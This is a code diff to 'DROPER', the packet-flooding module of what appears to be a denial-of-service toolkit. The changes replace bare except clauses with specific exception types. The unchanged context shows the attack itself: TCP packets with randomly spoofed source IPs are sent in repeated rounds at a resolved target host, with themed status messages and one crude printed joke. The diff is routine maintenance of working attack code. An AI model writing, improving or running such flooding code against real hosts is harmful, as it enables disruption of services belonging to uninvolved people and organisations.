@@ -39,7 +39,7 @@ def droperize(ip, sport, rounds):
             IP_p.src = randIP()
             try:
                 IP_p.dst = ip
-            except:
+            except (OSError, socket.error, ssl.SSLError, Scapy_Exception):
                 print("[Error] [AI] [DROPER] Imposible to resolve IP from 'target' -> [Aborting!]\n")
                 break
             TCP_l = TCP()
@@ -53,9 +53,9 @@ def droperize(ip, sport, rounds):
                     send(f, verbose=0)
                 print("[Info] [AI] [DROPER] Firing 'deuterium bosons' ["+str(n)+"] -> [DROPING!]")
                 time.sleep(1) # sleep time required for balanced sucess
-            except:
+            except (OSError, socket.error, ssl.SSLError, Scapy_Exception):
                 print("[Error] [AI] [DROPER] Failed to engage with 'deuterium bosons' ["+str(n)+"]")
-    except:
+    except Exception:  # was: bare except
         print("[Error] [AI] [DROPER] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class DROPER(object):
@@ -69,7 +69,7 @@ class DROPER(object):
             sport = 443
         try:
             ip = socket.gethostbyname(target)
-        except:
+        except (OSError, socket.error, ssl.SSLError):
             try:
                 import dns.resolver
                 r = dns.resolver.Resolver()
@@ -78,7 +78,7 @@ class DROPER(object):
                 a = r.resolve(url.netloc, "A") # A record
                 for rd in a:
                     ip = str(rd)
-            except:
+            except Exception:  # was: bare except
                 ip = target
         if ip == "127.0.0.1" or ip == "localhost":
             print("[Info] [AI] [DROPER] Sending message '1/0 %====D 2 Ur ;-0' to 'localhost' -> [OK!]\n")
